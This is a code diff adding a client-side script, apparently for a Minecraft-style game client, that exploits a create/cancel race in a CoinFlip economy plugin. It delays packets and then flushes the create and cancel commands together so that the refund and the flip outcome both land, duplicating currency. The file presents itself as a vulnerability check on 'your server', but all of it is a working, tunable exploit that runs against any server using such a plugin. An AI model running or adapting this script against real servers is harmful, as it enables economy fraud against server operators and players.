@@ -1,0 +1,53 @@
+// dupe_coinflip - CoinFlip create/cancel refund race
+//
+// Creates a coinflip and cancels it in the same flushed burst. Exploits a
+// CoinFlip plugin that refunds the stake on cancel but has already committed the
+// flip (or credits a win) - so both the refund and the flip outcome land.
+//
+// Run:  .scripts run dupe_coinflip
+// Read: watch your balance across runs and relog-recount. A net gain that
+//       outpaces the stake = VULNERABLE refund handling.
+//
+// NOTE: set the commands + chat strings to match YOUR CoinFlip plugin. Defaults
+// are placeholders; a wrong CREATE_CMD just does nothing useful.
+
+const STAKE       = 1000;
+const CREATE_CMD  = "/cf " + STAKE;    // create a flip for STAKE
+const CANCEL_CMD  = "/cf cancel";      // cancel your open flip
+const CREATED_MSG = "created";         // chat text when a flip is created
+const REFUND_MSG  = "refund";          // chat text when a stake is refunded
+const ATTEMPTS    = 3;                 // how many create/cancel bursts to try
+
+function oneBurst() {
+    command(".packet delay on");
+    waitSeconds(0.15);
+    command(CREATE_CMD);               // queued
+    command(CANCEL_CMD);               // queued right behind it
+    waitSeconds(0.2);
+    command(".packet flush");          // release both together
+
+    let created = waitForChat(CREATED_MSG, 2) != null;
+    let refunded = waitForChat(REFUND_MSG, 2) != null;
+    command(".packet delay off");
+    return created && refunded;        // both in one cycle is the red flag
+}
+
+function main() {
+    if (!inWorld()) { error("Join your server first."); }
+    print("CoinFlip refund race: " + ATTEMPTS + " create/cancel bursts at stake " + STAKE + ".");
+    print("Note your balance now.");
+
+    let hits = 0;
+    repeat (ATTEMPTS) {
+        if (oneBurst()) { hits += 1; }
+        waitSeconds(1);
+    }
+
+    print("Done. 'created + refunded in the same cycle' fired " + hits + "/" + ATTEMPTS + " times.");
+    print("Now compare your balance to the start and relog. Net gain beyond normal flip variance = VULNERABLE.");
+    print("If CREATE/CANCEL messages never matched, set CREATED_MSG/REFUND_MSG to your plugin's wording.");
+}
+
+function onStop() {
+    command(".packet delay off");
+}
